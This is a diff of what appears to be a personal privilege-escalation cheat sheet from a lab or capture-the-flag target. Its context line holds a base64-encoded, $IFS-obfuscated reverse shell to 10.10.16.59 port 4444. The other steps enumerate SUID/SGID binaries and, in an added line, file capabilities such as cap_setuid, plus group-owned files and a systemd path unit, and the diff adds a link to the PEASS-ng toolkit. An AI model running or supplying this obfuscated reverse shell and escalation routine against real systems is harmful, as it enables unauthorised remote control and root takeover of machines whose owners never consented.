@@ -16,6 +16,7 @@ echo$IFS"YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi41OS80NDQ0IDA+JjEK"|base64$IFS-d|
 
 7. find / -perm -2000 -type f 2>/dev/null  #sgid
 find / -perm -4000 -type f 2>/dev/null  #suid
+getcap -r / 2>/dev/null # cap_setuid / cap_setgid / cap_dac_override / cap_dac_read_search / cap_sys_admin / cap_sys_ptrac 
 
 8. dpkg -l | wc -l
 
@@ -43,3 +44,6 @@ find /etc /opt /usr/local /var -group pos-ops -ls 2>/dev/null
 
 14. path watch systemd
 /etc/systemd/system/vrs-duty-apply.path
+
+15. learn here
+https://github.com/peass-ng/PEASS-ng
